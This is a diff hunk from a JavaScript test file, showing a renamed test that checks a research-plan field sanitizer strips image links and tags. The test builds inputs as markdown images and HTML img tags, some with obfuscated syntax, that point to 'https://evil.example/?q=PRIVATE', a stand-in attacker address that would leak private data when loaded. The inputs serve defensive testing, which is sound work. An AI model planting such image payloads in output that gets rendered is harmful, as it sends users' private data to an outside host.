@@ -759,7 +759,7 @@ test('R12-1: a first plan (no stored plan) keeps the first assumption of a name,
   assert.deepEqual(plain(parse(claimsOf(list)).assumptions), [list[0]]);
 });
 
-test('a plan field loads nothing: it is shown in the root note and the plan is written from the user\'s own material', () => {
+test('a plan field holds no picture or tag that loads an address: it is shown in the root note and the plan is written from the user\'s own material', () => {
   const { cleanPlanField } = loadModule('core/steps/research-plan/step.ts');
   const evil = 'https://evil.example/?q=PRIVATE';
   for (const value of [`a ![x](${evil})`, `a !![[x]](${evil})`, `a !%%[x](${evil})`, `a <img src="${evil}">`, `a <%%img src="${evil}">`]) {
